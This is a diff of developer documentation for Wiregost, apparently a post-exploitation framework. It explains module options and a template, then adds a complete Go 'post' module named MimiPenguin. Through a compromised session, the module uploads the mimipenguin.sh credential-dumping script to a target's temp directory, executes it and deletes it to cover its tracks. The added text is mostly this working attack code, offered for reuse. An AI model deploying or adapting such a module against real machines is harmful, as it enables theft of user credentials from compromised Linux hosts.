@@ -70,7 +70,7 @@ Wiregost will not find it.
 * `notes`:          Any additional notes/information/links useful for the module
 
 ---
-* `options`:        Options are stored as a `map[string]*Option`. Most of the time, `string` is also the name of the option.
+* `options`:        Options are stored as a `map[string]*Option`. Most of the time, the `string` index value is also the name of the option.
     - `name`        - Name of the option
     - `value`       - Default value for the option
     - `required`    - Is the option required (you should give a default value if true)
@@ -80,6 +80,7 @@ Wiregost will not find it.
                       This is not always required, and in many cases not used at all.
     - `description` - A description for the option.
 
+**NOTE**: **VERY IMPORTANT !!** The `Session` option is required for a post module ! Any session methods called will check if this option if set, so don't forget it !
 
 ---
 ## 2) Module Template
@@ -114,14 +115,14 @@ var modLog = log.ServerLogger("path/to/module/directory", "module")
 // [ Module Methods ] ------------------------------------------------------------------------//
 
 // Run - Module entrypoint.
-func (s *Post) Run(requestID int32, command string) (result string, err error) {
+func (s *Post) Run(command string) (result string, err error) {
 
 	return "Module executed", nil
 }
 
 ```
 
-* `package main`        - Replace `main` with name of you package (incidentally, the name of the package directory)
+* `package main`        - Replace `main` with the name of you package (incidentally, the name of the package directory)
 * `type Post struct`    - Replace `Post` with the name you wish, preferably the same as the module name in the metadata file. Replace all occurences of `Post`
                           with this name.
 * `mod.Path = []string{"post", "path/to/module/directory"}` - Keep the `"post"` and replace `"path/to/module/directory"` with the path to your module package.
@@ -136,3 +137,105 @@ session, and for providing status to the console.
 ---
 ## 3) Module Logic 
 
+The logic of the module is contained in the `Run(command string) (result string, err error)` function. As said before, you don't need to make use of this `command` parameter.
+Below is the complete `module.go` file, where we made the changes prescribed in the preceding section.
+
+```go
+package MimiPenguin
+
+import (
+	"fmt"
+	"path/filepath"
+	"strings"
+	"time"
+
+	"github.com/maxlandon/wiregost/server/assets"
+	"github.com/maxlandon/wiregost/server/log"
+	"github.com/maxlandon/wiregost/server/module"
+)
+
+// [ Base Methods ] ------------------------------------------------------------------------//
+
+// MimiPenguin - A single stage DNS implant
+type MimiPenguin struct {
+	*module.Module
+}
+
+// New - Instantiates a reverse DNS module, empty.
+func New() *MimiPenguin {
+	mod := &MimiPenguin{&module.Module{}}
+	mod.Path = []string{"post/linux/x64/bash/credentials/MimiPenguin"}
+	return mod
+}
+
+var modLog = log.ServerLogger("post/linux/x64/bash/credentials/MimiPenguin", "module")
+
+// [ Module Methods ] ------------------------------------------------------------------------//
+
+func (s *MimiPenguin) Run(command string) (result string, err error) {
+
+	// Check options
+	if ok, err := s.CheckRequiredOptions(); !ok {
+		return "", err
+	}
+
+	// Check session
+	sess, err := s.GetSession()
+	if sess == nil {
+		return "", err
+	}
+
+	// Options
+	src := filepath.Join(assets.GetModulesDir(), strings.Join(s.Path, "/"), "src/mimipenguin.sh")
+	rpath := filepath.Join(s.Options["TempDirectory"].Value, "mimipenguin.sh")
+	timeout := time.Second * 30
+
+	// Upload MimiPenguin script on target
+	s.ModuleEvent(fmt.Sprintf("Uploading MimiPenguin bash script in %s ...", s.Options["TempDirectory"].Value))
+	result, err = s.Upload(src, rpath, timeout)
+	if err != nil {
+		return "", err
+	} else {
+		s.ModuleEvent(result)
+	}
+
+	// Execute Script
+	s.ModuleEvent("Running script ...")
+	time.Sleep(time.Millisecond * 500)
+	result, err = s.Execute(rpath, []string{}, timeout)
+	if err != nil {
+		return "", err
+	} else {
+		s.ModuleEvent(result)
+	}
+
+	// Delete script
+	s.ModuleEvent("Deleting script ...")
+	result, err = s.Remove(rpath, timeout)
+	if err != nil {
+		return "", err
+	} else {
+		s.ModuleEvent(result)
+	}
+
+	return "Module executed", nil
+}
+```
+
+We will go through this module, explaining the various things dones and functions called:
+* `s.CheckRequiredOptions()`    - Checks if all required options for the module have a value.
+* `s.GetSession()`              - Finds the session identified by the "Session" option, and returns it found. Here, the module returns an error if no session is found.
+
+* `// Options`                  - You can see, in the 3 lines following this comment, how to access the module's option values
+
+* `s.ModuleEvent("event to push")` - This function is used to send status back to the console. The status is a string, that you can format any way you want.
+
+* `result, err = s.Upload(src, rpath, timeout)` - This method is defined in the base Module type, like all other methods that interact with the session. In this case, 
+                                                  `Upload()` will upload a file (the mimipenguin.sh script) to the session's target.
+                                            
+* `result, err = s.Execute(rpath, []string{}, timeout)` - Another function that you invoke on the session, which executes a program, with optional arguments and timeout.
+
+* `if err != nil { return "", err }`    - Usually, you will want to push events to the console with `s.ModuleEvent()` when the event is a success/info. When the event is
+                                          an error, you will want to `return ""` (no result) and `err`, to notify the module has exited with an error
+
+* `return "Module executed", nil`       - If the module functions goes here, everything went fine and you return a result, and no error.
